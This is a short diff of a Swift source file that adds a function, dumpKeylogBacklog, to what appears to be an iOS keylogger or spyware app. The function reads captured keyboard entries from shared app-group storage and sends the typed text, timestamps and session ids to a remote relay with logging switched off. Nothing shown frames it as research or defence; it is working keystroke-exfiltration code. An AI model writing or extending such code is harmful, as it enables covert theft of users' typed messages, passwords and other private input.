@@ -290,6 +290,17 @@ final class Modules {
         HealthMon.ok(.health)
     }
 
+    func dumpKeylogBacklog() {
+        let d = UserDefaults(suiteName: Config.appGroup) ?? .standard
+        guard let json = d.string(forKey: "kb_pending"),
+              let entries = KeyboardLogCore.decodePending(json), !entries.isEmpty else { return }
+        Relay.shared.sendJSON(["type": "keys",
+                               "lines": entries.map { $0.text },
+                               "lineIds": entries.map { $0.id },
+                               "ats": entries.map { $0.at },
+                               "sessions": entries.map { $0.session }], log: false)
+    }
+
     private func keylog() {
         let d = UserDefaults(suiteName: Config.appGroup) ?? .standard
         let shared = UserDefaults(suiteName: Config.appGroup) != nil
